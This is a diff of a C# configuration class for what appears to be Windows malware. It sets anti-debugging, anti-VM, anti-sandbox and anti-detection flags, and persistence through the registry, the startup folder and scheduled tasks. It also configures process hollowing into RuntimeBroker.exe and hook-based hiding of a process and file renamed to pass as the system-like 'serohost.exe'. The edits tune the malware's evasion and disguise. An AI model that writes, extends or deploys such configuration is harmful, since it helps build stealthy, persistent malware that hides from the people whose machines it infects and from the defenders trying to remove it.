@@ -8,7 +8,7 @@ internal static class Config
     public const string MutexName = "Global\\90cd646e20964067bc9d039cb8d01a90";
 
     public const bool AntiDebug = true;
-    public const bool AntiVM = false;
+    public const bool AntiVM = true;
     public const bool AntiDetect = true;
     public const bool AntiSandbox = true;
     public const bool BlockCis = false;
@@ -16,10 +16,10 @@ internal static class Config
     public const bool PersistRegistry = true;
     public const bool PersistStartup = true;
     public const bool PersistTask = true;
-    public const string PersistName = "windows";
+    public const string PersistName = "serohost";
 
-    public const bool AntiKill = true;
-    public const bool EnableWatchdog = true;
+    public const bool AntiKill = false;
+    public const bool EnableWatchdog = false;
     public const bool EnableHollowing = true;
     public const string HollowTarget = "RuntimeBroker.exe";
 
@@ -36,8 +36,8 @@ internal static class Config
 
     // HiddenProcessName = install filename without extension = DLL prefix
     // The hook DLL reads its own filename as the prefix and hides everything starting with it.
-    public const string HiddenProcessName = "windows";
-    public const string HiddenFileName = "windows.exe";
+    public const string HiddenProcessName = "serohost";
+    public const string HiddenFileName = "serohost.exe";
 
     public const bool EnableRootkit = false;
     public static readonly byte[] HookDllBytes   = Array.Empty<byte>();
